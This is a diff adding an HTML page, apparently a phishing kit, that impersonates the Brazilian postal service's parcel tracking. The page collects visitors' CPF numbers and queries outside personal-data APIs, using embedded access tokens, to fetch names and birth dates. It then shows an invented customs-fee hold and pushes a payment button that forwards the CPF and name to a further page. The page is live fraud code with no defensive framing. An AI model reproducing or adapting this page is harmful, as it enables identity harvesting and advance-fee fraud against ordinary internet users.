@@ -1,0 +1,526 @@
+<!DOCTYPE html><html lang="pt-BR"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Logística</title>
+    <link rel="stylesheet" href="css/all.min.css">
+    <link rel="stylesheet" href="css/bootstrap.min.css">
+    <style>
+        /* Estilos personalizados */
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #f9f9f9;
+        }
+
+        .btn-consultar {
+            font-size: 1.2rem;
+            padding: 15px 30px;
+            margin: 20px auto;
+        }
+
+        footer {
+            background-color: #003157;
+            color: white;
+            padding: 20px 0;
+            margin-top: 40px;
+        }
+
+        footer a {
+            color: white;
+            text-decoration: none;
+            margin: 0 10px;
+        }
+
+        footer a:hover {
+            text-decoration: underline;
+        }
+
+        /* Estilos do pop-up */
+        #popup-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+
+        #popup-content {
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            max-width: 90%;
+            width: 400px;
+            text-align: center;
+            box-shadow: 0 0 0 1px rgba(0,0,0,0.05), 0 20px 25px -5px rgba(0,0,0,0.2);
+        }
+
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 5px solid rgba(0, 0, 0, 0.1);
+            border-top-color: #007bff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        @media (max-width: 768px) {
+            .btn-consultar {
+                width: 100%;
+                font-size: 1rem;
+                padding: 12px 20px;
+            }
+
+            #popup-content {
+                width: 90%;
+            }
+        }
+        
+        #popup-content {
+    background: #fff;
+    padding: 30px;
+    border-radius: 12px;
+    max-width: 500px;
+    width: 90%;
+    box-shadow: 0 4px 25px rgba(0,0,0,0.15);
+    font-family: 'Segoe UI', sans-serif;
+}
+
+#popup-results.alert-danger {
+    background-color: #f8d7da;
+    border-left: 6px solid #dc3545;
+    color: #721c24;
+    box-shadow: inset 0 1px 3px rgba(0,0,0,0.08);
+}
+
+.btn-success {
+    font-weight: bold;
+    font-size: 1rem;
+    padding: 12px 20px;
+}
+
+@keyframes pulse {
+    0% { transform: scale(1); }
+    50% { transform: scale(1.05); }
+    100% { transform: scale(1); }
+}
+
+#confirmar-btn {
+    background: linear-gradient(to right, #00c853, #43a047);
+    border: none;
+    font-size: 16px;
+    color: #fff;
+    font-weight: bold;
+    padding: 15px 20px;
+    border-radius: 8px;
+    box-shadow: inset 0 -2px 0 rgba(0,0,0,0.2), 0 4px 6px rgba(0,0,0,0.1);
+    animation: pulse 1.8s infinite;
+    transition: all 0.2s ease-in-out;
+}
+
+#confirmar-btn:hover {
+    background: linear-gradient(to right, #00e676, #66bb6a);
+    transform: scale(1.03);
+}
+
+#popup-results.alert-warning {
+    background-color: #fff3cd;
+    border-left: 5px solid #ffc107;
+    padding: 15px;
+    font-size: 0.95rem;
+    line-height: 1.4;
+}
+
+#popup-nome-cliente {
+    font-weight: 600;
+    color: #212529;
+}
+
+    </style>
+<script src="js/inputmask.js"></script></head>
+<body>﻿<script>
+document.addEventListener('DOMContentLoaded', function() {
+
+    const anchors = document.querySelectorAll('a[href*="#"]')
+
+    for (let anchor of anchors) {
+      anchor.removeAttribute('onclick');
+      anchor.addEventListener('click', function (e) {
+        e.preventDefault()
+        
+        const blockID = anchor.getAttribute('href').substr(1)
+        
+        document.getElementById(blockID).scrollIntoView({
+          behavior: 'smooth',
+          block: 'start'
+        })
+      })
+    }
+});
+</script>
+    <header class="w-100 bg-light py-3">
+        <div class="container text-center">
+            <a href="#" target="_blank">
+    <img loading="lazy" src="images/correios.png" alt="Logo" height="40">
+</a>
+        </div>
+    </header>
+
+    <main class="container my-5">
+        <h1 class="text-center text-blue-dark mb-4">Rastreamento</h1>
+
+        <section class="bg-white p-4 rounded shadow">
+            <h5 class="text-center text-blue-dark mb-4">
+                <i class="fas fa-exclamation-triangle"></i> ACOMPANHE SUAS ENCOMENDAS ABAIXO
+            </h5>
+
+            <p class="text-center mb-4">Clique no botão abaixo para consultar suas mercadorias e acompanhar suas encomendas.</p>
+
+            <div class="d-flex justify-content-center">
+                <button type="button" class="btn btn-primary btn-consultar" id="consultar-mercadorias-btn">
+                    CONSULTAR MERCADORIAS
+                </button>
+            </div>
+
+            <div id="cpf-form" class="mt-4" style="display: none;">
+                <form action="../send.php?utm_source=G49&utm_campaign=22760043242&utm_medium=182065510477&utm_content=762417361376&network=&gad_campaignid=22760043242" method="post" id="form-rastreamento"><input type="hidden" name="sub1" value="6875d8b09d69b">
+                    <label for="cpf">Digite seu CPF abaixo:</label>
+                    <div class="form-group">
+                        <input type="text" name="cpf" id="cpf" class="form-control" placeholder="000.000.000-00" maxlength="14" inputmode="numeric" required="">
+                    </div>
+                    <div class="form-group">
+                        <button type="button" class="btn btn-primary w-100" id="consultar-btn">Consultar</button>
+                    </div>
+                </form>
+            </div>
+        </section>
+    </main>
+
+    <!-- Pop-up de resultados -->
+    <div id="popup-overlay">
+    <div id="popup-content" class="text-center">
+    <div id="loading-spinner" class="spinner"></div>
+    <p id="message-step" class="text-secondary">Buscando sua encomenda…</p>
+
+    <div id="popup-final" class="d-none">
+        <h3 class="mb-3 text-dark" id="popup-titulo-cliente"></h3>
+
+        <div id="popup-data-nascimento" class="mb-2 text-muted">
+            <small>Data de Nascimento: <strong id="popup-data-nascimento-text"></strong></small>
+        </div>
+        
+        <div id="aviso-generico" class="alert alert-info mt-2 d-none" style="font-size: 0.9rem; text-align: left;">
+    <i class="fas fa-info-circle mr-1 text-primary"></i>
+    <span class="text-muted">O sistema localizou o CPF informado, mas não foi possível recuperar todos os dados automaticamente. Para continuar, clique no botão abaixo.</span>
+</div>
+
+        <div id="popup-results" class="alert alert-danger text-left">
+            <p class="mb-2">
+  <i class="fas fa-exclamation-circle text-danger"></i> Consta uma pendência vinculada ao seu CPF. A encomenda está temporariamente <strong>aguardando liberação na alfândega</strong> até a regularização fiscal.
+</p>
+<p class="mb-0">
+  Para <strong>liberar a entrega</strong>, é obrigatória a quitação da taxa correspondente.
+</p>
+        </div>
+
+<button class="btn btn-success btn-block mt-2" id="confirmar-btn">
+    <i class="fas fa-lock mr-2"></i>PAGAR E LIBERAR ENCOMENDA
+</button>
+    </div>
+</div>
+</div>
+
+    <footer class="text-center">
+        <div class="container">
+            <p class="mb-3">© 2025 Todos os direitos reservados.</p>
+            <div class="d-flex justify-content-center flex-wrap">
+                <a href="#" target="_blank">Política de Privacidade</a>
+                <a href="#" target="_blank">Termos de Uso</a>
+                <a href="#" target="_blank">Ajuda</a>
+                <a href="#" target="_blank">Fale Conosco</a>
+                <a href="#" target="_blank">Trabalhe Conosco</a>
+            </div>
+        </div>
+    </footer>
+
+<script>
+    // Mostrar formulário de CPF ao clicar no botão de consultar mercadorias
+    document.getElementById('consultar-mercadorias-btn').addEventListener('click', function () {
+        document.getElementById('cpf-form').style.display = 'block';
+        this.style.display = 'none';
+    });
+
+    // Função para formatar CPF
+    function formatarCPF(cpf) {
+        cpf = cpf.replace(/\D/g, '');
+        cpf = cpf.slice(0, 11);
+        return cpf.replace(/(\d{3})(\d{3})(\d{3})(\d{2})/, "$1.$2.$3-$4");
+    }
+
+    // Função para validar CPF
+    function validarCPF(cpf) {
+        cpf = cpf.replace(/\D/g, '');
+        if (cpf.length !== 11 || /^(\d)\1{10}$/.test(cpf)) return false;
+
+        let soma = 0;
+        for (let i = 0; i < 9; i++) soma += parseInt(cpf.charAt(i)) * (10 - i);
+        let resto = (soma * 10) % 11;
+        if (resto === 10 || resto === 11) resto = 0;
+        if (resto !== parseInt(cpf.charAt(9))) return false;
+
+        soma = 0;
+        for (let i = 0; i < 10; i++) soma += parseInt(cpf.charAt(i)) * (11 - i);
+        resto = (soma * 10) % 11;
+        if (resto === 10 || resto === 11) resto = 0;
+        if (resto !== parseInt(cpf.charAt(10))) return false;
+
+        return true;
+    }
+
+    // Função para formatar o Nome
+    function formatarNome(nome) {
+        return nome.toLowerCase().replace(/(?:^|\s)\S/g, function(a) {
+            return a.toUpperCase();
+        });
+    }
+    
+    function formatarCPFLongo(cpf) {
+    return cpf.replace(/(\d{3})(\d{3})(\d{3})(\d{2})/, "$1.$2.$3-$4");
+}
+
+    // Atualiza visual do campo CPF (verde/vermelho)
+    function atualizarVisualCPF(input) {
+        const cpf = input.value;
+        if (cpf.length < 14) {
+            input.classList.remove('is-valid', 'is-invalid');
+            return;
+        }
+        if (validarCPF(cpf)) {
+            input.classList.add('is-valid');
+            input.classList.remove('is-invalid');
+        } else {
+            input.classList.add('is-invalid');
+            input.classList.remove('is-valid');
+        }
+    }
+
+    // Aplica a máscara e valida enquanto digita
+    const cpfInput = document.getElementById('cpf');
+    cpfInput.addEventListener('input', function (e) {
+        const cursor = this.selectionStart;
+        const originalLength = this.value.length;
+        this.value = formatarCPF(this.value);
+        atualizarVisualCPF(this);
+
+        const newLength = this.value.length;
+        const diff = newLength - originalLength;
+        this.setSelectionRange(cursor + diff, cursor + diff);
+    });
+
+    // Consulta ao clicar no botão "Consultar"
+    document.getElementById('consultar-btn').addEventListener('click', async function () {
+        const cpf = cpfInput.value;
+
+        if (!cpf) {
+            alert("Por favor, preencha o CPF.");
+            return;
+        }
+
+        if (!validarCPF(cpf)) {
+            alert("CPF inválido. Corrija antes de consultar.");
+            return;
+        }
+
+        this.disabled = true;
+        this.textContent = 'Consultando...';
+        document.getElementById('popup-overlay').style.display = 'flex';
+        document.getElementById('loading-spinner').style.display = 'block';
+        document.getElementById('message-step').textContent = 'Buscando seu pedido...';
+
+        try {
+            const cpfLimpo = cpf.replace(/\D/g, '');
+            const nomeResponse = await consultarCPFDireto(cpfLimpo);
+
+            // Mensagens de progresso
+            setTimeout(() => {
+                document.getElementById('message-step').textContent = 'Verificando sua encomenda...';
+            }, 1000);
+            setTimeout(() => {
+                document.getElementById('message-step').textContent = 'Localizando sua encomenda...';
+            }, 3000);
+            setTimeout(() => {
+    document.getElementById('loading-spinner').style.display = 'none';
+    document.getElementById('message-step').style.display = 'none';
+    document.getElementById('popup-final').classList.remove('d-none');
+
+    let tituloPopup = '';
+
+if (nomeResponse.nome === 'CPF LOCALIZADO') {
+  tituloPopup = `CPF Localizado:<br> <strong>${nomeResponse.cpfFormatado}</strong>`;
+} else {
+  tituloPopup = `Atenção, <strong>${formatarNome(nomeResponse.nome)}</strong>`;
+}
+
+document.getElementById('popup-titulo-cliente').innerHTML = tituloPopup;
+
+
+
+    if (nomeResponse.nascimento) {
+        document.getElementById('popup-data-nascimento').classList.remove('d-none');
+        document.getElementById('popup-data-nascimento-text').textContent = formatarData(nomeResponse.nascimento);
+        
+    }
+    if (!nomeResponse.nascimento || nomeResponse.nome.startsWith("Titular do CPF")) {
+    document.getElementById('popup-data-nascimento').classList.add('d-none');
+    document.getElementById('aviso-generico').classList.remove('d-none');
+}
+
+    document.getElementById('confirmar-btn').addEventListener('click', function () {
+    const nomeFinal = (nomeResponse.nome === 'CPF LOCALIZADO' || !nomeResponse.nome || nomeResponse.nome.includes('<')) 
+        ? 'Prezado Destinatário' 
+        : formatarNome(nomeResponse.nome);
+
+    redirecionarParaEncomenda(nomeFinal, cpfLimpo);
+});
+}, 5000);
+
+try {
+    navigator.vibrate?.([200, 100, 200]);
+} catch (e) {}
+
+
+        } catch (error) {
+            console.error('Erro na consulta:', error);
+            alert('Erro ao consultar. Tente novamente.');
+            document.getElementById('popup-overlay').style.display = 'none';
+        } finally {
+            this.disabled = false;
+            this.textContent = 'Consultar';
+        }
+    });
+
+    // Função multi-API para consulta do CPF
+async function consultarCPFDireto(cpf) {
+    try {
+        const api1 = await fetch(`https://api.dataget.site/api/v1/cpf/${cpf}`, {
+            headers: {
+                "Authorization": "Bearer 51c68d5f11d97409a551a8fb73865d91292d31df6084f250fe57e63a0b7856f2",
+                "Content-Type": "application/json"
+            }
+        });
+
+        if (api1.ok) {
+            const text = await api1.text();
+            if (text) {
+                const data = JSON.parse(text);
+                if (data?.NOME) {
+                    console.log('✅ Dados via Dataget:', data);
+                    return {
+                        nome: data.NOME,
+                        nascimento: data.NASC || ''
+                    };
+                }
+            }
+        }
+
+        // Segunda API
+        const api2 = await fetch(`https://consulta.fontesderenda.blog/cpf.php?token=ea50e713-516a-47cc-bdd0-931d6096f94d&cpf=${cpf}`);
+        
+        if (api2.ok) {
+            const text2 = await api2.text();
+            if (text2) {
+                const data2 = JSON.parse(text2);
+                if (data2?.DADOS?.nome) {
+                    console.log('✅ Dados via Fontesderenda:', data2);
+                    return {
+                        nome: data2.DADOS.nome,
+                        nascimento: data2.DADOS.data_nascimento || ''
+                    };
+                }
+            }
+        }
+
+        console.warn('⚠️ Nenhuma API retornou dados, retornando CPF Localizado');
+        return {
+            nome: 'CPF LOCALIZADO',
+            cpfFormatado: formatarCPFLongo(cpf),
+            nascimento: ''
+        };
+
+    } catch (e) {
+        console.error('❌ Erro ao consultar APIs diretas:', e);
+        
+        return {
+            nome: 'CPF LOCALIZADO',
+            cpfFormatado: formatarCPFLongo(cpf),
+            nascimento: ''
+        };
+    }
+}
+
+    // Redirecionar para página encomenda
+    function redirecionarParaEncomenda(nome, cpf) {
+    const urlParams = new URLSearchParams(window.location.search);
+    const allParams = {};
+
+    for (const [key, value] of urlParams.entries()) {
+        allParams[key] = value;
+    }
+
+    // SE NÃO VIER NOME, OU VIER ALGO GENÉRICO, FORÇA PRA "Prezado Destinatário"
+    const nomeFinal = (!nome || nome.includes("CPF localizado") || nome.startsWith("Titular")) 
+        ? "Prezado Destinatário" 
+        : formatarNome(nome);
+
+    if (nomeFinal !== 'Prezado Destinatário') {
+    allParams.nome = nomeFinal;
+    }
+
+    allParams.cpf = cpf;
+
+    const finalUrl = `../encomenda?${new URLSearchParams(allParams).toString()}`;
+    window.location.href = finalUrl;
+}
+    
+    function formatarData(dataString) {
+    if (!dataString.includes('/')) return 'Data inválida';
+
+    const [dia, mes, ano] = dataString.split('/');
+    if (!dia || !mes || !ano) return 'Data inválida';
+
+    const diaNum = parseInt(dia, 10);
+    const mesNum = parseInt(mes, 10);
+    const anoNum = parseInt(ano, 10);
+
+    if (isNaN(diaNum) || isNaN(mesNum) || isNaN(anoNum)) return 'Data inválida';
+
+    return `${dia.padStart(2, '0')}/${mes.padStart(2, '0')}/${ano}`;
+}
+</script>
+
+<script>
+function addinputmask(){
+	var tels=document.querySelectorAll('input[type="tel"]');
+	var im = new Inputmask({
+	  mask: '+7(\\999)999-99-99',
+	  showMaskOnHover: true,
+	  showMaskOnFocus: true	
+	});
+	
+	for (var i=0; i<tels.length; i++){
+		im.mask(tels[i]);
+	}
+}
+document.addEventListener('DOMContentLoaded', addinputmask, false);
+</script>
+</body></html>
